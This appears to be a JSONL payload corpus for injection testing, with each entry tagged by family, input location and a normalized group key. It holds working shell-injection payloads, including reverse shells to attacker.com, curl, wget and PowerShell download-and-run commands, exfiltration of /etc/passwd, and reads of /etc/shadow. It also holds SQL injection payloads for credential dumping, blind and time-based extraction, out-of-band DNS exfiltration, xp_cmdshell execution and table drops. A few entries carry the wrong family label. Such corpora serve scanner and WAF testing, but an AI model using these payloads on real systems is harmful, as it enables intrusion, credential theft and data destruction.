+{"value": "&& cat /etc/passwd", "family": "shell", "where": "form", "group": "shell&& cat /etc/passwd"}
+{"value": "&& cat /etc/shadow", "family": "shell", "where": "form", "group": "shell&& cat /etc/shadow"}
+{"value": "&& echo 'injected'\n", "family": "shell", "where": "query", "group": "shell&& echo 'injected'\n"}
+{"value": "&& uname -a", "family": "shell", "where": "query", "group": "shell&& uname -a"}
+{"value": "; (echo injected; whoami)", "family": "shell", "where": "json", "group": "shell; (echo injected; whoami)"}
+{"value": "; (id; uname -a)", "family": "shell", "where": "json", "group": "shell; (id; uname -a)"}
+{"value": "; bash -i >& /dev/tcp/attacker.com/4444 0>&1", "family": "shell", "where": "json", "group": "shell; bash -i >& /dev/tcp/attacker.com/0 0>&"}
+{"value": "; cat /etc/passwd", "family": "shell", "where": "json", "group": "shell; cat /etc/passwd"}
+{"value": "; cat /etc/shadow", "family": "shell", "where": "form", "group": "shell; cat /etc/shadow"}
+{"value": "; chmod +x /tmp/m.sh", "family": "shell", "where": "json", "group": "shell; chmod  x /tmp/m.sh"}
+{"value": "; curl http://host14.example", "family": "shell", "where": "json", "group": "shell; curl http://attacker.com"}
+{"value": "; curl http://host14.example/?data=$(cat /etc/passwd)", "family": "shell", "where": "form", "group": "shell; curl http://attacker.com/?data=$(cat /"}
+{"value": "; curl http://host14.example/malware.sh -o /tmp/m.sh; sh /tmp/m.sh", "family": "shell", "where": "json", "group": "shell; curl http://attacker.com/malware.sh -o"}
+{"value": "; e${IFS}cho injected", "family": "shell", "where": "json", "group": "shell; e${ifs}cho injected"}
+{"value": "; echo \"$(whoami)\"", "family": "shell", "where": "form", "group": "shell; echo \"$(whoami)\""}
+{"value": "; echo $(echo \"$(whoami)\")", "family": "shell", "where": "query", "group": "shell; echo $(echo \"$(whoami)\")"}
+{"value": "; echo $(whoami)", "family": "shell", "where": "form", "group": "shell; echo $(whoami)"}
+{"value": "; echo $PATH", "family": "shell", "where": "json", "group": "shell; echo $path"}
+{"value": "; echo $USER", "family": "shell", "where": "json", "group": "shell; echo $user"}
+{"value": "; echo 'injected; ls -la'", "family": "shell", "where": "json", "group": "shell; echo 'injected; ls -la'"}
+{"value": "; echo 'malicious' > /tmp/malicious.txt", "family": "shell", "where": "query", "group": "shell; echo 'malicious' > /tmp/malicious.txt"}
+{"value": "; echo Y2F0IC9ldGMvcGFzc3dk | base64 -d | bash", "family": "shell", "where": "form", "group": "shell; echo T | base0 -d | bash"}
+{"value": "; echo injected", "family": "shell", "where": "json", "group": "shell; echo injected"}
+{"value": "; echo injected\\; ls", "family": "shell", "where": "json", "group": "shell; echo injected\\; ls"}
+{"value": "; echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMjcuMC4wLjEvNjY2Ng== | base64 -d | bash", "family": "shell", "where": "json", "group": "shell; echo ymfzacatasa T== | base0 -d | bash"}
+{"value": "; env", "family": "shell", "where": "query", "group": "shell; env"}
+{"value": "%253B%2520id", "family": "shell", "where": "form", "group": "shell; id"}
+{"value": "%3B%20id", "family": "shell", "where": "query", "group": "shell; id"}
+{"value": "; id", "family": "shell", "where": "form", "group": "shell; id"}
+{"value": "; Invoke-WebRequest -Uri http://host14.example/malware.ps1 -OutFile C:\\Windows\\Temp\\m.ps1; powershell -ExecutionPolicy Bypass -File C:\\Windows\\Temp\\m.ps1", "family": "shell", "where": "json", "group": "shell; invoke-webrequest -uri http://attacker"}
+{"value": "; ls -la", "family": "shell", "where": "json", "group": "shell; ls -la"}
+{"value": "; ls -la #", "family": "shell", "where": "form", "group": "shell; ls -la #"}
+{"value": "; ls -la && whoami || echo failed", "family": "shell", "where": "json", "group": "shell; ls -la && whoami || echo failed"}
+{"value": "; nc attacker.com 4444 -e /bin/bash", "family": "shell", "where": "json", "group": "shell; nc attacker.com 0 -e /bin/bash"}
+{"value": "; netstat -an", "family": "shell", "where": "form", "group": "shell; netstat -an"}
+{"value": "; perl -e 'print id'", "family": "shell", "where": "json", "group": "shell; perl -e 'print id'"}
+{"value": "; powershell -EncodedCommand JABXAGUAYgA9ACJXaG8gSSBhbSIiOwAkAFcAZQBiAC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAiADsA", "family": "shell", "where": "query", "group": "shell; powershell -encodedcommand T"}
+{"value": "; powershell -EncodedCommand SQBFAFgAUABMAGEAYwBlAC4AZQB4AGU=", "family": "shell", "where": "json", "group": "shell; powershell -encodedcommand T="}
+{"value": "; ps aux", "family": "shell", "where": "query", "group": "shell; ps aux"}
+{"value": "; python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"attacker.com\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"])'", "family": "shell", "where": "json", "group": "shell; python -c 'import socket,subprocess,os"}
+{"value": "; sleep 15", "family": "shell", "where": "json", "group": "shell; sleep 0"}
+{"value": "; wget http://host14.example/malware.sh -O /tmp/m.sh; sh /tmp/m.sh", "family": "shell", "where": "json", "group": "shell; wget http://attacker.com/malware.sh -o"}
+{"value": "; whoami", "family": "shell", "where": "json", "group": "shell; whoami"}
+{"value": "`echo \\whoami\\`", "family": "shell", "where": "query", "group": "shell`echo \\whoami\\`"}
+{"value": "| dir", "family": "shell", "where": "query", "group": "shell| dir"}
+{"value": "| env", "family": "shell", "where": "json", "group": "shell| env"}
+{"value": "| id", "family": "shell", "where": "query", "group": "shell| id"}
+{"value": "| nc attacker.com 4444 -e /bin/sh", "family": "shell", "where": "form", "group": "shell| nc attacker.com 0 -e /bin/sh"}
+{"value": "| whoami", "family": "shell", "where": "form", "group": "shell| whoami"}
+{"value": "sort=1; EXEC sp_configure 'Ole Automation Procedures',1; RECONFIGURE; DECLARE @o INT; EXEC sp_OACreate 'WScript.Shell',@o OUT; EXEC sp_OAMethod @o,'Run',NULL,'cmd /c whoami > C:\\temp\\o.txt';-- -", "family": "shell", "where": "json", "group": "sql; exec sp_configure 'ole automation proc"}
+{"value": "<object data=\"data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjxzY3JpcHQ+YWxlcnQoZG9jdW1lbnQuZG9tYWluKTwvc2NyaXB0Pjwvc3ZnPg==\"></object>", "family": "shell", "where": "json", "group": "xss<object data=\"data:image/svg xml;base0,T"}
+{"value": "SELECT * FROM items WHERE id = '123' OR 'a'='a'", "family": "sql", "where": "form", "group": "nosql'0' or 'a'='a'"}
+{"value": "SELECT * FROM reviews WHERE rating = 5 OR '1'='1'", "family": "sql", "where": "query", "group": "nosql'0'='0'"}
+{"value": "SELECT * FROM orders WHERE order_id = 'abc' OR 'x'='x'", "family": "sql", "where": "form", "group": "nosql'abc' or 'x'='x'"}
+{"value": "SELECT * FROM logs WHERE type = 'access' OR '1'='1'", "family": "sql", "where": "json", "group": "nosql'access' or '0'='0'"}
+{"value": "SELECT * FROM events WHERE type = 'access' OR '1'='1' IN (SELECT type FROM events)", "family": "sql", "where": "form", "group": "nosql'access' or '0'='0' in (select type from"}
+{"value": "SELECT * FROM users WHERE username = 'admin' OR '1'='1'", "family": "sql", "where": "form", "group": "nosql'admin' or '0'='0'"}
+{"value": "SELECT * FROM users WHERE username = 'admin' OR 'x'='x'", "family": "sql", "where": "query", "group": "nosql'admin' or 'x'='x'"}
+{"value": "SELECT * FROM products WHERE category = 'clothing' OR '1'='1'", "family": "sql", "where": "form", "group": "nosql'clothing' or '0'='0'"}
+{"value": "SELECT * FROM products WHERE category = 'electronics' OR '1'='1'", "family": "sql", "where": "form", "group": "nosql'electronics' or '0'='0'"}
+{"value": "SELECT * FROM logs WHERE event = 'error' OR '1'='1' ALLOW FILTERING", "family": "sql", "where": "json", "group": "nosql'error' or '0'='0' allow filtering"}
+{"value": "SELECT * FROM logs WHERE type = 'error' OR 'a'='a'", "family": "sql", "where": "json", "group": "nosql'error' or 'a'='a'"}
+{"value": "SELECT * FROM logs WHERE event = 'login' OR '1'='1'", "family": "sql", "where": "json", "group": "nosql'login' or '0'='0'"}
+{"value": "SELECT * FROM logs WHERE event = 'login' OR 'x'='x'", "family": "sql", "where": "json", "group": "nosql'login' or 'x'='x'"}
+{"value": "SELECT * FROM users WHERE email = 'test@example.com' OR '1'='1'", "family": "sql", "where": "json", "group": "nosql'test@example.com' or '0'='0'"}
+{"value": "SELECT * FROM customers WHERE email = 'test@example.com' OR 'a'='a'", "family": "sql", "where": "json", "group": "nosql'test@example.com' or 'a'='a'"}
+{"value": "SELECT * FROM users WHERE role = 'user' OR '1'='1'", "family": "sql", "where": "query", "group": "nosql'user' or '0'='0'"}
+{"value": "SELECT * FROM sessions WHERE user_id = 'xyz' OR '1'='1'", "family": "sql", "where": "form", "group": "nosql'xyz' or '0'='0'"}
+{"value": "SELECT * FROM transactions WHERE amount < 100 OR '1'='1' IN (SELECT amount FROM transactions)", "family": "sql", "where": "json", "group": "nosql< 0 or '0'='0' in (select amount from tr"}
+{"value": "username=admin\");DROP TABLE audit;-- -", "family": "sql", "where": "json", "group": "sql\");drop table audit;-- -"}
+{"value": "expr=\"SELECT password FROM sys.user$ WHERE name=CHR(83)||CHR(89)||CHR(83)\"", "family": "sql", "where": "json", "group": "sql\"select password from sys.user$ where na"}
+{"value": "x' AND (ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>>b)&1=1-- -", "family": "sql", "where": "json", "group": "sql' and (ascii(substring((select password "}
+{"value": "TrackingId=abc' AND (SELECT 'x' FROM users WHERE username='administrator')='x", "family": "sql", "where": "json", "group": "sql' and (select 'x' from users where usern"}
+{"value": "email=user@example.com' AND (SELECT 1 FROM (SELECT pg_sleep(5))x) IS NOT NULL-- -", "family": "sql", "where": "json", "group": "sql' and (select 0 from (select pg_sleep(0)"}
+{"value": "X-Forwarded-For: 1' AND (SELECT 1 FROM (SELECT(BENCHMARK(5000000,MD5(1))))x)-- -", "family": "sql", "where": "form", "group": "sql' and (select 0 from (select(benchmark(0"}
+{"value": "' AND (SELECT 1 FROM information_schema.columns WHERE table_name='users') --", "family": "sql", "where": "json", "group": "sql' and (select 0 from information_schema."}
+{"value": "' AND (SELECT 1 FROM users WHERE admin=1 LIMIT 1) --", "family": "sql", "where": "form", "group": "sql' and (select 0 from users where admin=0"}
+{"value": "admin' AND (SELECT CASE WHEN ASCII(SUBSTR(user,1,1))=83 THEN 1 ELSE 1/0 END FROM dual)=1-- -", "family": "sql", "where": "query", "group": "sql' and (select case when ascii(substr(use"}
+{"value": "x' AND (SELECT COUNT(*) FROM users)>5-- -", "family": "sql", "where": "form", "group": "sql' and (select count(*) from users)>0-- -"}
+{"value": "user=x' AND 1=(SELECT to_char(XMLType(chr(60)||chr(126)||SUBSTR((SELECT password FROM app_users WHERE username='admin'),1,30)||chr(62))) FROM dual)-- -", "family": "sql", "where": "query", "group": "sql' and 0=(select to_char(xmltype(chr(0)||"}
+{"value": "' AND 1=1--", "family": "sql", "where": "json", "group": "sql' and 0=0--"}
+{"value": "' AND 1=2-- -", "family": "sql", "where": "json", "group": "sql' and 0=0-- -"}
+{"value": "user@example.com' AND 1=CAST((SELECT password FROM users WHERE username='admin') AS int)-- -", "family": "sql", "where": "form", "group": "sql' and 0=cast((select password from users"}
+{"value": "x' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT username FROM (SELECT username, ROWNUM rn FROM (SELECT username FROM all_users ORDER BY username)) WHERE rn=1))-- -", "family": "sql", "where": "json", "group": "sql' and 0=ctxsys.drithsx.sn(0,(select user"}
+{"value": "x' AND ASCII(SUBSTRING((SELECT password FROM users WHERE id=1),1,1))>77-- -", "family": "sql", "where": "form", "group": "sql' and ascii(substring((select password f"}
+{"value": "' AND BENCHMARK(5000000,MD5(0x41))-- -", "family": "sql", "where": "query", "group": "sql' and benchmark(0,md0(0x0))-- -"}
+{"value": "Bob' AND extractvalue(1,concat(0x7e,(SELECT user())))-- -", "family": "sql", "where": "form", "group": "sql' and extractvalue(0,concat(0x0e,(select"}
+{"value": "X-Forwarded-For: 1' AND extractvalue(1,concat(0x7e,(SELECT concat(user,0x3a,authentication_string) FROM mysql.user LIMIT 1)))-- -", "family": "sql", "where": "json", "group": "sql' and extractvalue(0,concat(0x0e,(select"}
+{"value": "X-Forwarded-For: 203.0.113.5' AND extractvalue(1,concat(0x7e,@@datadir))-- -", "family": "sql", "where": "form", "group": "sql' and extractvalue(0,concat(0x0e,@@datad"}
+{"value": "tracking=abc' AND IF(1=1,SLEEP(5),0)-- -", "family": "sql", "where": "query", "group": "sql' and if(0=0,sleep(0),0)-- -"}
+{"value": "ref=SAVE10' AND pg_sleep(8)-- -&_cb=RANDOM123", "family": "sql", "where": "form", "group": "sql' and pg_sleep(0)-- -&_cb=T"}
+{"value": "q=widget' AND SLEEP(0)-- -", "family": "sql", "where": "query", "group": "sql' and sleep(0)-- -"}
+{"value": "q=widget' AND SLEEP(5)-- -", "family": "sql", "where": "json", "group": "sql' and sleep(0)-- -"}
+{"value": "name=x' AND UNICODE(SUBSTR((SELECT tbl_name FROM sqlite_master WHERE type='table' LIMIT 1),1,1))>96-- -", "family": "sql", "where": "form", "group": "sql' and unicode(substr((select tbl_name fr"}
+{"value": "x' OR '1'='1'-- -", "family": "sql", "where": "query", "group": "sql' or '0'='0'-- -"}
+{"value": "' OR (SELECT COUNT(*) FROM information_schema.schemata)=2 --", "family": "sql", "where": "query", "group": "sql' or (select count(*) from information_s"}
+{"value": "' OR (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='information_schema')>0 --", "family": "sql", "where": "query", "group": "sql' or (select count(*) from information_s"}
+{"value": "' OR 1=1 LIMIT 1 OFFSET 2 --", "family": "sql", "where": "form", "group": "sql' or 0=0 limit 0 offset 0 --"}
+{"value": "' OR 1=1 ORDER BY id ASC LIMIT 1-- -", "family": "sql", "where": "json", "group": "sql' or 0=0 order by id asc limit 0-- -"}
+{"value": "' OR 1=1 UNION SELECT NULL, NULL, @@character_set_database --", "family": "sql", "where": "json", "group": "sql' or 0=0 union select null, null, @@char"}
+{"value": "' OR 1=1 UNION SELECT NULL, NULL, @@innodb_log_file_size --", "family": "sql", "where": "query", "group": "sql' or 0=0 union select null, null, @@inno"}
+{"value": "' OR 1=1 UNION SELECT NULL, NULL, @@tmpdir --", "family": "sql", "where": "query", "group": "sql' or 0=0 union select null, null, @@tmpd"}
+{"value": "' OR 1=1--", "family": "sql", "where": "form", "group": "sql' or 0=0--"}
+{"value": "' OR 1=1/*", "family": "sql", "where": "form", "group": "sql' or 0=0/*"}
+{"value": "' OR CAST(1 AS INT)=1/*", "family": "sql", "where": "json", "group": "sql' or cast(0 as int)=0/*"}
+{"value": "' OR is_admin=1 LIMIT 1-- -", "family": "sql", "where": "form", "group": "sql' or is_admin=0 limit 0-- -"}
+{"value": "' OR SLEEP(5) --", "family": "sql", "where": "query", "group": "sql' or sleep(0) --"}
+{"value": "' OR SLEEP(5)--", "family": "sql", "where": "json", "group": "sql' or sleep(0)--"}
+{"value": "filter=-1' UNION SELECT 'c1','c2','c3','c4','c5','c6','c7'-- -", "family": "sql", "where": "json", "group": "sql' union select 'c0','c0','c0','c0','c0',"}
+{"value": "-1' UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b JOIN (SELECT 3)c-- -", "family": "sql", "where": "form", "group": "sql' union select * from (select 0)a join ("}
+{"value": "-1' UNION SELECT 1,2,CONCAT(username,0x3a,password) FROM users WHERE 'a'='a", "family": "sql", "where": "form", "group": "sql' union select 0,0,concat(username,0x0a,"}
+{"value": "-1' UNION SELECT 1,2,GROUP_CONCAT(table_name),4 FROM mysql.innodb_table_stats WHERE database_name=database()-- -", "family": "sql", "where": "json", "group": "sql' union select 0,0,group_concat(table_na"}
+{"value": "?q=x' UNION SELECT 1,@@version,3-- -", "family": "sql", "where": "query", "group": "sql' union select 0,@@version,0-- -"}
+{"value": "zz' UNION SELECT 1,group_concat(sql,0x0a),3 FROM sqlite_master WHERE type='table'-- -", "family": "sql", "where": "json", "group": "sql' union select 0,group_concat(sql,0x0a),"}
+{"value": "user=admin' UNION SELECT @@VERSION,NULL-- -", "family": "sql", "where": "json", "group": "sql' union select @@version,null-- -"}
+{"value": "q=x' UNION SELECT CONCAT_WS(':',user,host),2 FROM mysql.user-- -", "family": "sql", "where": "json", "group": "sql' union select concat_ws(':',user,host),"}
+{"value": "-1' UNION SELECT CONCAT_WS(0x3a,username,password) FROM users LIMIT 0,1-- -", "family": "sql", "where": "form", "group": "sql' union select concat_ws(0x0a,username,p"}
+{"value": "search=x' UNION SELECT DB_NAME()+' | '+SYSTEM_USER,NULL-- -", "family": "sql", "where": "query", "group": "sql' union select db_name() ' | ' system_us"}
+{"value": "x' UNION SELECT DB_NAME()+'|'+SYSTEM_USER,2-- -", "family": "sql", "where": "json", "group": "sql' union select db_name() '|' system_user"}
+{"value": "lang=1' UNION SELECT directory_name,directory_path FROM all_directories-- -", "family": "sql", "where": "form", "group": "sql' union select directory_name,directory_"}
+{"value": "q=1' UNION SELECT LOAD_FILE(0x2f6574632f706173737764),NULL-- -", "family": "sql", "where": "query", "group": "sql' union select load_file(T),null-- -"}
+{"value": "' UNION SELECT NULL, NULL, @@hostname --", "family": "sql", "where": "json", "group": "sql' union select null, null, @@hostname --"}
+{"value": "' UNION SELECT NULL, NULL, @@log_bin --", "family": "sql", "where": "form", "group": "sql' union select null, null, @@log_bin --"}
+{"value": "abc' UNION SELECT NULL,'r2',NULL,NULL,NULL--", "family": "sql", "where": "json", "group": "sql' union select null,'r0',null,null,null-"}
+{"value": "code=' UNION SELECT NULL,@@version,NULL-- -", "family": "sql", "where": "json", "group": "sql' union select null,@@version,null-- -"}
+{"value": "abc' UNION SELECT NULL,version(),NULL,NULL,NULL--", "family": "sql", "where": "json", "group": "sql' union select null,version(),null,null,"}
+{"value": "ref=1' UNION SELECT pg_read_file('/etc/passwd',0,2000),NULL-- -", "family": "sql", "where": "query", "group": "sql' union select pg_read_file('/etc/passwd"}
+{"value": "token=abc123' UNION SELECT sql FROM sqlite_master-- -", "family": "sql", "where": "json", "group": "sql' union select sql from sqlite_master-- "}
+{"value": "search=x' UNION SELECT sql,NULL FROM sqlite_master WHERE type='table'-- -", "family": "sql", "where": "form", "group": "sql' union select sql,null from sqlite_mast"}
+{"value": "uid=1' UNION SELECT user()/*!,*/0x3a,version()-- -", "family": "sql", "where": "json", "group": "sql' union select user()/*!,*/0x0a,version("}
+{"value": "x' UNION SELECT USER,NULL FROM DUAL-- -", "family": "sql", "where": "json", "group": "sql' union select user,null from dual-- -"}
+{"value": "q=test' UNION SELECT version(),2-- -", "family": "sql", "where": "json", "group": "sql' union select version(),0-- -"}
+{"value": "filter=1' UNION SELECT version(),NULL-- -", "family": "sql", "where": "form", "group": "sql' union select version(),null-- -"}
+{"value": "' || 'a' LIKE 'a'-- -", "family": "sql", "where": "form", "group": "sql' || 'a' like 'a'-- -"}
+{"value": "' || (SELECT UTL_HTTP.REQUEST('http://host79.example/'||(SELECT password FROM users WHERE rownum=1)) FROM dual)-- -", "family": "sql", "where": "json", "group": "sql' || (select utl_http.request('http://at"}
+{"value": "WHERE uid='' OR '1'='1' AND password='' OR '1'='1'", "family": "sql", "where": "json", "group": "sql'' or '0'='0' and password='' or '0'='0'"}
+{"value": "WHERE username='' OR 1=1 -- ' AND password='x'", "family": "sql", "where": "json", "group": "sql'' or 0=0 -- ' and password='x'"}
+{"value": "x'' UNION SELECT name,type,3 FROM sysobjects WHERE xtype=''U''-- -", "family": "sql", "where": "json", "group": "sql'' union select name,type,0 from sysobje"}
+{"value": "admin'/**/AND/**/(SELECT(SLEEP(5)))/**/-- -", "family": "sql", "where": "form", "group": "sql'/**/and/**/(select(sleep(0)))/**/-- -"}
+{"value": "-1'/**/union/**/select/**/1,2,3,4,5-- -", "family": "sql", "where": "form", "group": "sql'/**/union/**/select/**/0,0,0,0,0-- -"}
+{"value": "1'; EXEC master..xp_dirtree '\\\\10.10.14.7\\share',1,1-- -", "family": "sql", "where": "json", "group": "sql'; exec master..xp_dirtree '\\\\0.0.0.0\\sh"}
+{"value": "x'; IF (LEN((SELECT CONVERT(VARCHAR(200),password_hash,2) FROM sys.sql_logins WHERE name='sa'))>40) WAITFOR DELAY '0:0:5'-- -", "family": "sql", "where": "json", "group": "sql'; if (len((select convert(varchar(0),pa"}
+{"value": "'; IF (SUBSTRING((SELECT name FROM sys.sql_logins WHERE principal_id=1),1,1)>CHAR(77)) WAITFOR DELAY '0:0:3'-- -", "family": "sql", "where": "json", "group": "sql'; if (substring((select name from sys.s"}
+{"value": "admin'; UPDATE users SET role='admin' WHERE username='attacker'-- -", "family": "sql", "where": "form", "group": "sql'; update users set role='admin' where u"}
+{"value": "'; WAITFOR DELAY '0:0:10'--", "family": "sql", "where": "json", "group": "sql'; waitfor delay '0:0:0'--"}
+{"value": "cat=books';SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END-- -", "family": "sql", "where": "json", "group": "sql';select case when (0=0) then pg_sleep(0"}
+{"value": "10 UNION SELECT NULL,NULL,'c'--", "family": "sql", "where": "query", "group": "sql'c'--"}
+{"value": "WHERE token='x' OR 1=1-- '", "family": "sql", "where": "json", "group": "sql'x' or 0=0-- '"}
+{"value": "2023 UNION SELECT NULL,'x',NULL,NULL,NULL,NULL--", "family": "sql", "where": "query", "group": "sql'x',null,null,null,null--"}
+{"value": "?id=1'||(SELECT/**/UTL_INADDR.GET_HOST_ADDRESS((SELECT/**/user/**/FROM/**/dual)||'.x.attacker.com')/**/FROM/**/dual)||'", "family": "sql", "where": "query", "group": "sql'||(select/**/utl_inaddr.get_host_addres"}
+{"value": "ncols=count(\"SELECT COUNT(*) FROM information_schema.columns WHERE table_name=0x7573657273\")", "family": "sql", "where": "json", "group": "sql(\"select count(*) from information_schem"}
+{"value": "filter=1 AND 1=CAST((SELECT current_user) AS int)-- -", "family": "sql", "where": "json", "group": "sql((select current_user) as int)-- -"}
+{"value": "id=-1 UNION SELECT version(),2,3-- -", "family": "sql", "where": "json", "group": "sql(),0,0-- -"}
+{"value": "id=1 UNioN SeLeCt null,version(),null-- -", "family": "sql", "where": "query", "group": "sql(),null-- -"}
+{"value": "9 UNION SELECT DB_NAME(),SYSTEM_USER--", "family": "sql", "where": "json", "group": "sql(),system_user--"}
+{"value": "page=1 UNION SELECT DB_NAME(),SYSTEM_USER-- -", "family": "sql", "where": "json", "group": "sql(),system_user-- -"}
+{"value": "id=1 UnIoN SeLeCt null,current_user,version()-- -", "family": "sql", "where": "json", "group": "sql()-- -"}
+{"value": "time.sleep(2**attempt)", "family": "sql", "where": "json", "group": "sql(0**attempt)"}
+{"value": "?id=1 AND extractvalue(1,CASE WHEN (ASCII(SUBSTRING(database(),1,1))>109) THEN concat(0x7e,version()) ELSE 1 END)-- -", "family": "sql", "where": "form", "group": "sql(0,case when (ascii(substring(database()"}
+{"value": "?q=1/*!50000AND*/extractvalue(1,concat(0x7e,(/*!50000SELECT*/@@version)))-- -", "family": "sql", "where": "json", "group": "sql(0,concat(0x0e,(/*!T*/@@version)))-- -"}
+{"value": "1/**/And/**/UpdateXml(1,Concat_Ws(char(126),version(),user()),1)-- -", "family": "sql", "where": "json", "group": "sql(0,concat_ws(char(0),version(),user()),0"}
+{"value": "page=1/**/OR/**/BENCHMARK(3000000,MD5(0x41))-- -", "family": "sql", "where": "form", "group": "sql(0,md0(0x0))-- -"}
+{"value": "1 AND IF(1=2,SLEEP(5),0)-- -", "family": "sql", "where": "query", "group": "sql(0=0,sleep(0),0)-- -"}
+{"value": "sort=(CASE%20WHEN%20(1=1)%20THEN%20pg_sleep(5)%20ELSE%201%20END)", "family": "sql", "where": "query", "group": "sql(case when (0=0) then pg_sleep(0) else 0"}
+{"value": "DBMS_PIPE.RECEIVE_MESSAGE(CHR(65),5)", "family": "sql", "where": "json", "group": "sql(chr(0),0)"}
+{"value": "uid=1 UNION SELECT GROUP_CONCAT(column_name SEPARATOR ','),2 FROM information_schema.columns WHERE table_name='users'-- -", "family": "sql", "where": "json", "group": "sql(column_name separator ','),0 from infor"}
+{"value": "-1 UNION SELECT 1,GROUP_CONCAT(column_name),3 FROM information_schema.columns WHERE table_name=0x7573657273-- -", "family": "sql", "where": "json", "group": "sql(column_name),0 from information_schema."}
+{"value": "1 PROCEDURE ANALYSE(EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version()))),1)", "family": "sql", "where": "json", "group": "sql(extractvalue(0,concat(0x0e,(select vers"}
+{"value": "-1 UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b JOIN (SELECT group_concat(schema_name) FROM information_schema.schemata)c-- -", "family": "sql", "where": "json", "group": "sql(select 0)a join (select 0)b join (selec"}
+{"value": "44 UNION SELECT NULL,(SELECT COLUMN_NAME+',' FROM INFORMATION_SCHEMA.COLUMNS WHERE TABLE_NAME='Users' FOR XML PATH('')),NULL--", "family": "sql", "where": "json", "group": "sql(select column_name ',' from information"}
+{"value": "-1 AND (SELECT DBMS_LDAP.INIT((SELECT user FROM dual)||'.oob.attacker.tld',80) FROM dual) IS NOT NULL-- -", "family": "sql", "where": "json", "group": "sql(select dbms_ldap.init((select user from"}
+{"value": "id=1 AND 1=(SELECT DBMS_PIPE.RECEIVE_MESSAGE('a',5) FROM dual)", "family": "sql", "where": "json", "group": "sql(select dbms_pipe.receive_message('a',0)"}
+{"value": "9 UNION SELECT NULL,NULL,(SELECT name+',' FROM master..sysdatabases FOR XML PATH('')),NULL--", "family": "sql", "where": "json", "group": "sql(select name ',' from master..sysdatabas"}
+{"value": "(SELECT SLEEP(5))", "family": "sql", "where": "form", "group": "sql(select sleep(0))"}
+{"value": "AND ASCII(SUBSTR((SELECT user FROM dual),i,1))=N", "family": "sql", "where": "json", "group": "sql(substr((select user from dual),i,0))=n"}
+{"value": "?id=1/**/AND/**/ASCII(SUBSTRING((SELECT/**/database()),1,1))/**/BETWEEN/**/97/**/AND/**/122", "family": "sql", "where": "form", "group": "sql(substring((select/**/database()),0,0))/"}
+{"value": "?id=1 AND SUBSTRING(system_user,1,1) LIKE '[a-m]'--", "family": "sql", "where": "form", "group": "sql(system_user,0,0) like '[a-m]'--"}
+{"value": "?id=-1/**/union/**/select/**/1,group_concat(table_name),3/**/from/**/mysql.innodb_table_stats-- -", "family": "sql", "where": "json", "group": "sql(table_name),0/**/from/**/mysql.innodb_t"}
+{"value": "?id=-1/*!50000UNION*//*!50000SELECT*/1,2,group_concat(table_name)/*!50000FROM*//*!50000information_schema.tables*/-- -", "family": "sql", "where": "json", "group": "sql(table_name)/*!T*//*!0information_schema"}
+{"value": "88 UNION SELECT NULL,NULL,string_agg(username||':'||email, E'\\n'),NULL FROM accounts--", "family": "sql", "where": "json", "group": "sql(username||':'||email, e'\\n'),null from "}
+{"value": "-1 UNION SELECT database_name,table_name,3 FROM mysql.innodb_table_stats-- -", "family": "sql", "where": "query", "group": "sql-0 union select database_name,table_name"}
+{"value": "/*!UNION*/ /*!SELECT*/", "family": "sql", "where": "form", "group": "sql/*!union*/ /*!select*/"}
+{"value": "1/*,*/UNION SELECT 1,@@version,3-- -", "family": "sql", "where": "query", "group": "sql0/*,*/union select 0,@@version,0-- -"}
+{"value": "id=1; IF(ASCII(SUBSTRING(DB_NAME(),1,1))>100) WAITFOR DELAY '0:0:3'--", "family": "sql", "where": "query", "group": "sql; if(ascii(substring(db_name(),0,0))>0) "}
+{"value": "1; SELECT pg_sleep(5);--", "family": "sql", "where": "query", "group": "sql; select pg_sleep(0);--"}
+{"value": "id=1; WAITFOR DELAY '0:0:5'--", "family": "sql", "where": "json", "group": "sql; waitfor delay '0:0:0'--"}
+{"value": "username=1;WAITFOR DELAY '0:0:5'--", "family": "sql", "where": "json", "group": "sql;waitfor delay '0:0:0'--"}
+{"value": "?id=-1 UNION SELECT 1,2,column_name FROM information_schema.columns WHERE table_name=0x7573657273-- -", "family": "sql", "where": "json", "group": "sql?id=-0 union select 0,0,column_name from"}
+{"value": "id=7 AND 1=1", "family": "sql", "where": "form", "group": "sqlid=0 and 0=0"}
+{"value": "product_id=-1 UNION SELECT o,2,3 FROM cmd_exec-- -", "family": "sql", "where": "json", "group": "sqlproduct_id=-0 union select o,0,0 from cm"}
+{"value": "product_id=1 UNION SELECT 1,table_name,3 FROM INFORMATION_schema.TABLES-- -", "family": "sql", "where": "json", "group": "sqlproduct_id=0 union select 0,table_name,0"}
+{"value": "public,pg_catalog,information_schema", "family": "sql", "where": "json", "group": "sqlpublic,pg_catalog,information_schema"}
+{"value": "UnIoN SeLeCt", "family": "sql", "where": "json", "group": "sqlunion select"}
+{"value": "UNION SELECT 1,2,3", "family": "sql", "where": "form", "group": "sqlunion select 0,0,0"}
+{"value": "xp_cmdshell whoami", "family": "sql", "where": "json", "group": "sqlxp_cmdshell whoami"}
+{"value": "{\"email\":\"user@example.com' AND IF(SUBSTRING(version(),1,1)='8',SLEEP(5),0)-- -\"}", "family": "sql", "where": "form", "group": "sql{\"email\":\"a@b.com' and if(substring(vers"}
+{"value": "{\"email\":\"user@example.com' AND SLEEP(5)-- -\"}", "family": "sql", "where": "json", "group": "sql{\"email\":\"a@b.com' and sleep(0)-- -\"}"}
